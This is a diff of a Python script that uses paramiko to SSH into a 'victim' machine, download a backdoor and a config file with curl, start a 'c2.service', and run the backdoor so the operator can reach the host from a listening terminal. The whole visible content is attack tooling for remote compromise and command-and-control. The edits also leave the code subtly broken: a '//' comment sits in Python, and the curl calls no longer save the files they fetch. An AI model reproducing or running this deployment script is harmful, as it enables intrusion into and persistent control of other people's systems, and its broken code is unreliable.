@@ -4,6 +4,8 @@ import paramiko
 
 import config
 
+// Run this script to setup the payload
+
 target_ip = config.VICTIM_IP
 port = 22
 username = "user"
@@ -34,14 +36,14 @@ try:
 
 
     # get backdoor
-    backdoor_link = f"{repo_path}/main/outgoing.py\n"
-    shell_channel.send((f"curl -o payload.py {backdoor_link}").encode())
+    backdoor_link = f"{repo_path}/main/backdoor.py\n"
+    shell_channel.send((f"curl {backdoor_link}").encode())
     time.sleep(1)
     print("Backdoor has been downloaded to victim machine")
 
     # get config
     config_link = f"{repo_path}/main/config.py\n"
-    shell_channel.send((f"curl -O {config_link}").encode())
+    shell_channel.send((f"curl {config_link}").encode())
     time.sleep(1)
     print("Config has been downloaded to victim machine")
 
@@ -58,13 +60,15 @@ try:
     time.sleep(2)
     # run payload
     shell_channel.send(b"sudo systemctl start c2.service\n")
-    shell_channel.send(b"journalctl -u  --no-pager\n")
 
     time.sleep(1)
-    shell_channel.send(b"python /bin/payload.py")
+    shell_channel.send(b"python /bin/backdoor.py")
 
     print("Payload has run, use the listening terminal to access host. Ending start script.")
     time.sleep(3)
+
+    
+   
 
 finally:
     # close the connection
